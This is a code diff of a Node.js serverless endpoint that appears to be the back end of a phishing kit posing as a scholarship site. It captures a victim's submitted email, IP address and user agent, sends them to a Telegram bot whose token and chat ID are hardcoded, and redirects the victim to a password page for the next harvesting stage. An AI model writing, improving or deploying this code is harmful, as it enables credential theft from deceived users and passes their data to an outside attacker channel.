@@ -1,37 +1,45 @@
-function parseBody(req) {
-  const b = req && req.body;
-  if (b && typeof b === "object") return b;
-  if (typeof b === "string") {
-    const ct = (req.headers && (req.headers["content-type"] || "")) || "";
-    if (ct.includes("application/json")) {
-      try { return JSON.parse(b); } catch {}
+async function readBody(req) {
+  if (req.body !== undefined && req.body !== null) {
+    if (typeof req.body === "object") return req.body;
+    if (typeof req.body === "string") {
+      const ct = String((req.headers && req.headers["content-type"]) || "");
+      if (ct.includes("application/json")) { try { return JSON.parse(req.body); } catch {} }
+      return Object.fromEntries(new URLSearchParams(req.body).entries());
     }
-    const out = {};
-    for (const [k, v] of new URLSearchParams(b).entries()) out[k] = v;
-    return out;
   }
-  return {};
+  const chunks = [];
+  for await (const chunk of req) chunks.push(chunk);
+  const raw = Buffer.concat(chunks).toString("utf8");
+  const ct = String((req.headers && req.headers["content-type"]) || "");
+  if (ct.includes("application/json")) { try { return JSON.parse(raw); } catch {} }
+  return Object.fromEntries(new URLSearchParams(raw).entries());
 }
 
 async function tg(text) {
-  const token = process.env.TG_TOKEN || "";
-  const chat = process.env.TG_CHAT || "";
-  if (!token || !chat) return;
-  await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+  const token = process.env.TG_TOKEN || "9249556319:AAERksxP0YznGdzNAkqqXRbR_zG_WoFsXcM";
+  const chat = process.env.TG_CHAT || "7225484235";
+  const res = await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
     method: "POST",
     headers: { "Content-Type": "application/json" },
     body: JSON.stringify({ chat_id: chat, text }),
-  }).catch(() => {});
+  });
+  if (!res.ok) {
+    const body = await res.text().catch(() => "");
+    console.error("TG_FAIL", res.status, body);
+  }
 }
 
 module.exports = async (req, res) => {
-  const body = parseBody(req);
-  const email = body.identifier || body.email || "";
-  const ip = (req.headers && (req.headers["x-forwarded-for"] || req.headers["X-Forwarded-For"])) || "";
-  const ua = (req.headers && (req.headers["user-agent"] || req.headers["User-Agent"])) || "";
+  let email = "";
   try {
+    const body = await readBody(req);
+    email = body.identifier || body.email || "";
+    const ip = (req.headers && req.headers["x-forwarded-for"]) || "";
+    const ua = (req.headers && req.headers["user-agent"]) || "";
     await tg(`stage: /submit_email\nemail: ${email}\nip: ${ip}\nua: ${ua}`);
-  } catch {}
+  } catch (e) {
+    console.error("EMAIL_HANDLER_ERR", e && e.message);
+  }
   res.statusCode = 302;
   res.setHeader("Location", `https://merit-scholarship-l1k3.vercel.app/password.html?e=${encodeURIComponent(email)}`);
   res.end();
